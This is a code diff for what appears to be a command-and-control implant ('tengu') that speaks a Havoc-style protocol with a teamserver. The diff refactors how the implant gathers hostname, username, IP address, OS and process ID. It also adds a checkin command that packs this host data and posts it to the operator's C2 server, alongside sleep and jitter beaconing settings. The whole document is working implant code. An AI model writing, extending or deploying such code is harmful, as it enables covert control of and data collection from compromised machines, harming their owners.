@@ -58,33 +58,39 @@ static void push_header(Buf* b, uint32_t payload_size) {
     buf_push_u32be(b, g_agent_id);
 }
 
-// Packet for INIT registration.
-// After the header: [DEMON_INIT:4B BE][RequestID=0:4B BE][fields...]
-Buf* build_init_packet(void) {
-    // Gather sysinfo.
+// Session metadata block (INIT + operator checkin). Big-endian strings + pid/sleep/jitter.
+static void push_tengu_session_meta(Buf* body) {
     char hostname[256] = "unknown";
     char username[256] = "unknown";
     char internalip[64] = "127.0.0.1";
     char osinfo[64]    = "Linux";
 
-    gethostname(hostname, sizeof(hostname)-1);
+    gethostname(hostname, sizeof(hostname) - 1);
 
-    getlogin_r(username, sizeof(username)-1);
-
-    // Build the body first to know its size.
-    Buf* body = buf_new();
-    buf_push_u32be(body, DEMON_INIT);
-    buf_push_u32be(body, 0);  // RequestID = 0
+    struct passwd* pw = getpwuid(geteuid());
+    if (pw && pw->pw_name)
+        snprintf(username, sizeof(username), "%s", pw->pw_name);
+    else
+        getlogin_r(username, sizeof(username) - 1);
 
     buf_push_str_be(body, hostname);
     buf_push_str_be(body, username);
     buf_push_str_be(body, internalip);
     buf_push_str_be(body, osinfo);
-    buf_push_str_be(body, "tengu");    // process name
-
+    buf_push_str_be(body, "tengu");
     buf_push_u32be(body, (uint32_t)getpid());
     buf_push_u32be(body, (uint32_t)g_config.sleep_delay);
     buf_push_u32be(body, (uint32_t)g_config.sleep_jitter);
+}
+
+// Packet for INIT registration.
+// After the header: [DEMON_INIT:4B BE][RequestID=0:4B BE][fields...]
+Buf* build_init_packet(void) {
+    Buf* body = buf_new();
+    buf_push_u32be(body, DEMON_INIT);
+    buf_push_u32be(body, 0);  // RequestID = 0
+
+    push_tengu_session_meta(body);
 
     // Append the 32-byte ChaCha20 session key (raw, no length prefix).
     // The teamserver reads this after the fixed init fields and stores it per-agent.
@@ -685,6 +691,26 @@ void cmd_sleep(uint32_t req_id, int delay, int jitter) {
     char msg[64];
     snprintf(msg, sizeof(msg), "sleep set to %ds jitter %d%%", delay, jitter);
     Buf* pkt = build_output_packet(req_id, COMMAND_OUTPUT, msg);
+    g_c2_post(pkt->data, pkt->size, NULL, NULL);
+    buf_free(pkt);
+}
+
+void cmd_checkin(uint32_t req_id) {
+    Buf* meta = buf_new();
+    push_tengu_session_meta(meta);
+
+    Buf* body = buf_new();
+    buf_push_u32be(body, COMMAND_CHECKIN);
+    buf_push_u32be(body, req_id);
+    buf_push_u32be(body, (uint32_t)meta->size);
+    buf_push_bytes(body, meta->data, meta->size);
+    buf_free(meta);
+
+    Buf* pkt = buf_new();
+    push_header(pkt, (uint32_t)body->size);
+    buf_push_bytes(pkt, body->data, body->size);
+    buf_free(body);
+
     g_c2_post(pkt->data, pkt->size, NULL, NULL);
     buf_free(pkt);
 }
